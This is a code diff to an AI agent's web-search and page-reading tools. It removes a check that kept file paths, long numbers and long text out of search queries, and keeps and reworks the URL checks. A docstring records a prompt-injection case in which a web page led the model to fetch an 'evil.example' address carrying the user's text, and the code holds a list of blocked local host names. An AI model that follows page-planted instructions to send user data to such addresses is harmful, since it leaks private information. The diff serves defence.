@@ -8,9 +8,9 @@ model gets a few short cited passages and is told to prefer official sources.
 
 `read_url` is fetched by Exa's servers, never from this machine, so it cannot
 reach Atlas's own API or the local network (why the harness `web_fetch` was
-removed). Addresses that are not public are refused before anything is sent,
-and so are queries that look like they carry the user's data out: a file
-path, the workspace, a long number, or a wall of text.
+removed). Addresses that are not public, or that look like they carry the user's
+data to the site (`carried`), are refused before anything is sent. What is
+searched for is not checked: a query goes to Exa, not to whoever wrote a page.
 
 The key is read from `<data>/secrets/exa.key` at each call: never an
 environment variable (every shell command would inherit it), never shown.
@@ -33,7 +33,6 @@ from agent.tools.result import error
 
 API = "https://api.exa.ai"
 WEB_TOOLS = ("web_search", "read_url")
-MAX_QUERY = 300
 MAX_CHARS = 6000          # the read tools' budget, about 1,500 tokens
 PER_SITE, KEEP, ASK_FOR = 2, 5, 8
 HIGHLIGHT_CHARS = 600
@@ -89,17 +88,6 @@ def kind_of(url: str) -> str:
     return "other"
 
 
-def query_refusal(query: str) -> str | None:
-    """Why a query must not be sent: it may be carrying the user's data out."""
-    if len(query) > MAX_QUERY:
-        return f"the query is {len(query)} characters; keep it under {MAX_QUERY}: a few words that describe what to find."
-    if _PATHLIKE.search(query):
-        return "the query holds a file path; never send the user's files or paths to a search engine."
-    if _LONG_NUMBER.search(query):
-        return "the query holds a long number (an account, card or id number?); never send it to a search engine."
-    return None
-
-
 def url_refusal(url: str) -> str | None:
     """Only public web addresses. Exa fetches them, but nothing local is even named."""
     parsed = urlparse(url)
@@ -113,19 +101,20 @@ def url_refusal(url: str) -> str | None:
         pass
     if "." not in host or host == "localhost" or host.endswith((".local", ".localhost", ".internal", ".lan", ".home")):
         return f"{host} is not a public website."
-    return _carried(url, parsed)
+    return carried(url)
 
 
 MAX_URL = 500
 _DRIVE_IN_URL = re.compile(r"(?:^|[/=\s])[A-Za-z]:[/\\]|[$%]ATLAS_")
 
 
-def _carried(url: str, parsed: Any) -> str | None:
+def carried(url: str) -> str | None:
     """Why an address must not be fetched: it may be carrying the user's data out.
     The question was checked and the address was not, so a page could have the
     model read `https://evil.example/?d=<the user's text>` (2026-11-12). The part
-    after `?` and `#` gets the query's checks; the path only what no real address
+    after `?` and `#` may hold no path or long number; the path only what no real address
     holds (a drive path), since `/a/2026-11-05-12345678` is an ordinary article."""
+    parsed = urlparse(url)
     if len(url) > MAX_URL:
         return f"the address is {len(url)} characters; real page addresses are under {MAX_URL}. Use the page's own link."
     if _DRIVE_IN_URL.search(unquote(parsed.path)):
@@ -195,8 +184,7 @@ def web_tools(data_dir: Path, client: httpx.Client | None = None) -> list[Any]:
         """Search the web. Returns a few relevant passages, each with its source and link.
 
         Use it for facts about the world, news, prices, versions, people and places.
-        Never for the user's own files (use find_files), and never send their files'
-        contents, paths or numbers in a query. Cite what you use as [1], [2] with its link.
+        Never for the user's own files (use find_files). Cite what you use as [1], [2] with its link.
 
         Args:
             query: A few words or a short question, e.g. "2024 Nobel Prize in Physics winners".
@@ -205,8 +193,6 @@ def web_tools(data_dir: Path, client: httpx.Client | None = None) -> list[Any]:
         query = query.strip()
         if not query:
             return error("give web_search a query: a few words that describe what to find.")
-        if why := query_refusal(query):
-            return error(why)
         body: dict[str, Any] = {"query": query, "type": "auto", "numResults": ASK_FOR,
                                 "contents": {"highlights": {"query": query, "maxCharacters": HIGHLIGHT_CHARS}}}
         if recent:
@@ -248,8 +234,6 @@ def web_tools(data_dir: Path, client: httpx.Client | None = None) -> list[Any]:
             return error(why)
         if urlparse(url).path.lower().endswith(".pdf"):
             return error(f'that is a PDF: read it with read_file(path="{url}").')
-        if question and (why := query_refusal(question)):
-            return error(why)
         body: dict[str, Any] = {"urls": [url]}
         if question.strip():
             body["highlights"] = {"query": question.strip(), "maxCharacters": MAX_CHARS // 2}
@@ -281,4 +265,4 @@ def web_tools(data_dir: Path, client: httpx.Client | None = None) -> list[Any]:
     return [web_search, read_url]
 
 
-__all__ = ["WEB_TOOLS", "kind_of", "query_refusal", "read_key", "url_refusal", "web_tools", "write_key"]
+__all__ = ["WEB_TOOLS", "carried", "kind_of", "read_key", "url_refusal", "web_tools", "write_key"]
